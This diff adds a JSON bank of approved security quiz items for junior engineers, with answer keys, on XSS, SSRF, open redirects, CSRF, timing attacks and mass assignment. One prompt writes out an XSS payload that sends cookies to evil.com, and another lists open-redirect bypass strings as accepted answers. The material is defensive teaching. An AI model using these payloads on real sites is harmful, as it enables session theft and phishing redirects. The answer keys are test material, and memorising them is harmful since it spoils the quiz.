@@ -1,0 +1,236 @@
+[
+  {
+    "id": "sde1-sec-001",
+    "level": "sde1",
+    "category": "security",
+    "topic": "XSS Prevention",
+    "subtopic": "dangerouslySetInnerHTML",
+    "style": "spot-line",
+    "difficulty": 3,
+    "prompt": "A user submits `<img src=x onerror=fetch('https://evil.com?c='+document.cookie)>` as their bio, and it executes in other users' browsers! Tap the vulnerable line.",
+    "code": "function ProfileBio({ bio }) {\n  return (\n    <div className=\"bio\" dangerouslySetInnerHTML={{ __html: bio }} />\n  );\n}",
+    "payload": {
+      "lines": [
+        "function ProfileBio({ bio }) {",
+        "  return (",
+        "    <div className=\"bio\" dangerouslySetInnerHTML={{ __html: bio }} />",
+        "  );",
+        "}"
+      ],
+      "buggyLineIndices": [2],
+      "language": "jsx"
+    },
+    "correctAnswer": 2,
+    "acceptedVariants": [],
+    "explanation": "`dangerouslySetInnerHTML` bypasses React's automatic text escaping and executes raw HTML/JS payloads. Render `{bio}` as plain text, or sanitize with `DOMPurify.sanitize(bio)` if HTML is strictly required.",
+    "trap": "Rendering user-supplied markdown/HTML with `dangerouslySetInnerHTML` without `DOMPurify`.",
+    "feedback": {
+      "onCorrect": "Never pass unsanitized user input to `dangerouslySetInnerHTML`!",
+      "onWrong": "Line 3 injects raw `bio` HTML without escaping or `DOMPurify`."
+    },
+    "tags": ["xss", "react", "security"],
+    "status": "approved"
+  },
+  {
+    "id": "sde1-sec-002",
+    "level": "sde1",
+    "category": "security",
+    "topic": "Timing Attacks",
+    "subtopic": "Constant-Time Secret Comparison",
+    "style": "refactor-pick",
+    "difficulty": 3,
+    "prompt": "Which webhook/API-key verification avoids leaking prefix bytes via timing side-channels?",
+    "code": null,
+    "payload": {
+      "versionA": "if (req.headers['x-api-key'] === process.env.ADMIN_KEY) {\n  allow();\n}",
+      "versionB": "const a = Buffer.from(String(req.headers['x-api-key'] || ''));\nconst b = Buffer.from(process.env.ADMIN_KEY);\nif (a.length === b.length && crypto.timingSafeEqual(a, b)) {\n  allow();\n}",
+      "correctVersion": "B"
+    },
+    "correctAnswer": "B",
+    "acceptedVariants": [],
+    "explanation": "`===` returns early on the first mismatched byte. `crypto.timingSafeEqual` compares equal-length buffers in constant time.",
+    "trap": "Comparing HMAC signatures or API secrets with `===`.",
+    "feedback": {
+      "onCorrect": "`crypto.timingSafeEqual` prevents timing leaks!",
+      "onWrong": "Version A short-circuits on the first mismatched character."
+    },
+    "tags": ["crypto", "security"],
+    "status": "approved"
+  },
+  {
+    "id": "sde1-sec-003",
+    "level": "sde1",
+    "category": "security",
+    "topic": "SSRF",
+    "subtopic": "Fetching Arbitrary User URLs",
+    "style": "mcq",
+    "difficulty": 3,
+    "prompt": "Your backend has `/api/preview?url=...` that calls `fetch(req.query.url)`. An attacker passes `http://169.254.169.254/latest/meta-data/` (cloud metadata IP) or `http://127.0.0.1:27017`. What vulnerability is this, and how do you mitigate it? (Select all that apply)",
+    "code": null,
+    "payload": {
+      "multiSelect": true,
+      "options": [
+        { "id": "a", "label": "Server-Side Request Forgery (SSRF)" },
+        { "id": "b", "label": "Validate URL scheme (`https:` only) and block private/loopback/link-local IP ranges after DNS resolution" },
+        { "id": "c", "label": "Prefer an explicit domain allowlist when fetching external resources" },
+        { "id": "d", "label": "Enable `cors()` on Express — CORS blocks server-side `fetch()`" }
+      ],
+      "correctOptionIds": ["a", "b", "c"]
+    },
+    "correctAnswer": ["a", "b", "c"],
+    "acceptedVariants": [],
+    "explanation": "CORS only applies to browser requests — server-side `fetch()` ignores CORS! Always validate schemes, block private/metadata IPs (`127.0.0.0/8`, `169.254.169.254`, `10.0.0.0/8`), or allowlist domains.",
+    "trap": "Thinking CORS protects backend `fetch()` calls from SSRF.",
+    "feedback": {
+      "onCorrect": "SSRF mitigated — block internal/metadata IPs and enforce HTTPS!",
+      "onWrong": "CORS only runs in browsers, never on Node's `fetch()`."
+    },
+    "tags": ["ssrf", "security"],
+    "status": "approved"
+  },
+  {
+    "id": "sde1-sec-004",
+    "level": "sde1",
+    "category": "security",
+    "topic": "Password Reset Flows",
+    "subtopic": "Hashing Reset Tokens in DB",
+    "style": "true-or-myth",
+    "difficulty": 3,
+    "prompt": "Just like passwords, one-time password-reset tokens stored in MongoDB should be hashed (e.g. SHA-256) before saving, so a read-only DB leak doesn't let attackers reset accounts.",
+    "code": null,
+    "payload": {
+      "statement": "Just like passwords, one-time password-reset tokens stored in MongoDB should be hashed (e.g. SHA-256) before saving, so a read-only DB leak doesn't let attackers reset accounts.",
+      "isTrue": true
+    },
+    "correctAnswer": true,
+    "acceptedVariants": [],
+    "explanation": "True! Email the raw random token to the user, store only its SHA-256 hash + short `expiresAt` in MongoDB, and hash the incoming token to look it up.",
+    "trap": "Storing plaintext reset tokens in MongoDB.",
+    "feedback": {
+      "onCorrect": "Store hashed reset tokens with a short TTL!",
+      "onWrong": "Hashing reset tokens protects against read-only DB leaks."
+    },
+    "tags": ["auth", "crypto"],
+    "status": "approved"
+  },
+  {
+    "id": "sde1-sec-005",
+    "level": "sde1",
+    "category": "security",
+    "topic": "Open Redirects",
+    "subtopic": "Validating OAuth next/redirect URL",
+    "style": "edge-case-hunt",
+    "difficulty": 3,
+    "prompt": "After login, your app redirects to `res.redirect(req.query.next || '/')`. Type a malicious `next` query value that redirects the user to `evil.com` even if you check `next.startsWith('/')`!",
+    "code": "const next = String(req.query.next || '/');\nif (next.startsWith('/')) return res.redirect(next);",
+    "payload": {
+      "code": "const next = String(req.query.next || '/');\nif (next.startsWith('/')) return res.redirect(next);",
+      "acceptedAnswers": ["//evil.com", "//evil.com/login", "/\\evil.com"],
+      "hint": "Protocol-relative URLs start with two slashes..."
+    },
+    "correctAnswer": "//evil.com",
+    "acceptedVariants": ["//evil.com/login", "/\\evil.com"],
+    "explanation": "`//evil.com` starts with `'/'` so `startsWith('/')` passes, but browsers treat `//evil.com` as a protocol-relative redirect to `https://evil.com`! Check `next.startsWith('/') && !next.startsWith('//')` (and `!next.startsWith('/\\\\')`).",
+    "trap": "Checking only `next.startsWith('/')`.",
+    "feedback": {
+      "onCorrect": "Protocol-relative `//evil.com` caught!",
+      "onWrong": "Try `//evil.com` — it starts with `/` but redirects off-site."
+    },
+    "tags": ["open-redirect", "security"],
+    "status": "approved"
+  },
+  {
+    "id": "sde1-sec-006",
+    "level": "sde1",
+    "category": "security",
+    "topic": "Security Headers",
+    "subtopic": "Helmet & CSP",
+    "style": "match-nodes",
+    "difficulty": 2,
+    "prompt": "Match each HTTP security header to what it defends against.",
+    "code": null,
+    "payload": {
+      "mode": "connect",
+      "left": [
+        { "id": "l1", "label": "Content-Security-Policy (CSP)" },
+        { "id": "l2", "label": "Strict-Transport-Security (HSTS)" },
+        { "id": "l3", "label": "X-Content-Type-Options: nosniff" },
+        { "id": "l4", "label": "X-Frame-Options: DENY" }
+      ],
+      "right": [
+        { "id": "r1", "label": "Prevents clickjacking inside hidden iframes" },
+        { "id": "r2", "label": "Restricts which script/connect origins can execute (XSS defense)" },
+        { "id": "r3", "label": "Stops browsers from MIME-sniffing uploads as executable JS" },
+        { "id": "r4", "label": "Forces browsers to only connect over HTTPS" }
+      ],
+      "correctEdges": [
+        { "from": "l1", "to": "r2" },
+        { "from": "l2", "to": "r4" },
+        { "from": "l3", "to": "r3" },
+        { "from": "l4", "to": "r1" }
+      ]
+    },
+    "correctAnswer": { "l1": "r2", "l2": "r4", "l3": "r3", "l4": "r1" },
+    "acceptedVariants": [],
+    "explanation": "CSP restricts script execution; HSTS forces HTTPS; `nosniff` blocks MIME confusion; `X-Frame-Options: DENY` blocks clickjacking.",
+    "trap": "Disabling `helmet()` completely instead of tuning CSP for your CDN/API.",
+    "feedback": {
+      "onCorrect": "HTTP security headers matched!",
+      "onWrong": "CSP = XSS script allowlist, X-Frame-Options = clickjacking."
+    },
+    "tags": ["headers", "helmet", "security"],
+    "status": "approved"
+  },
+  {
+    "id": "sde1-sec-007",
+    "level": "sde1",
+    "category": "security",
+    "topic": "CSRF",
+    "subtopic": "Why GET Routes Must Not Mutate State",
+    "style": "short-answer",
+    "difficulty": 2,
+    "prompt": "Why is it dangerous to perform a state-changing action (like deleting an item or logging out) via an `app.get('/api/delete/:id')` route?",
+    "code": null,
+    "payload": {
+      "acceptedKeywords": ["csrf", "img", "link", "prefetch", "side effect", "cross-site"],
+      "sampleAnswer": "Any third-party `<img src>` or browser prefetch can trigger a GET request with cookies automatically (CSRF)."
+    },
+    "correctAnswer": "Any third-party `<img src>` or browser prefetch can trigger a GET request with cookies automatically (CSRF).",
+    "acceptedVariants": [],
+    "explanation": "GET requests should be safe and idempotent; browsers send `SameSite=Lax` cookies on top-level GET navigations and prefetch links, making mutating GET routes trivial CSRF targets.",
+    "trap": "Using `GET` links for destructive actions like `/delete` or `/promote`.",
+    "feedback": {
+      "onCorrect": "Never mutate state on `GET` — use `POST`/`DELETE`!",
+      "onWrong": "Think about CSRF / `<img src>` / browser link prefetching."
+    },
+    "tags": ["csrf", "http", "security"],
+    "status": "approved"
+  },
+  {
+    "id": "sde1-sec-008",
+    "level": "sde1",
+    "category": "security",
+    "topic": "Mass Assignment",
+    "subtopic": "Pick Explicit Fields",
+    "style": "fill-blank",
+    "difficulty": 2,
+    "prompt": "Prevent attackers from sending `{ role: 'admin', xp: 99999 }` in `PATCH /api/profile` by picking only allowed fields.",
+    "code": "const { fullName, bio } = parsed.data;\nawait User.findByIdAndUpdate(req.user.sub, { ${{0}}: { fullName, bio } });",
+    "payload": {
+      "template": "const { fullName, bio } = parsed.data;\nawait User.findByIdAndUpdate(req.user.sub, { ${{0}}: { fullName, bio } });",
+      "language": "javascript",
+      "inputMode": "typed",
+      "blanks": [{ "index": 0, "acceptedAnswers": ["set"], "caseSensitive": true }]
+    },
+    "correctAnswer": "set",
+    "acceptedVariants": [],
+    "explanation": "Destructuring only `{ fullName, bio }` from Zod-validated data and updating via `$set` blocks mass assignment of `role` or `xp`.",
+    "trap": "Passing `req.body` directly into `findByIdAndUpdate(id, req.body)`.",
+    "feedback": {
+      "onCorrect": "Explicit field picking + `$set` stops mass assignment!",
+      "onWrong": "Use `$set` with explicitly picked fields."
+    },
+    "tags": ["mass-assignment", "security"],
+    "status": "approved"
+  }
+]
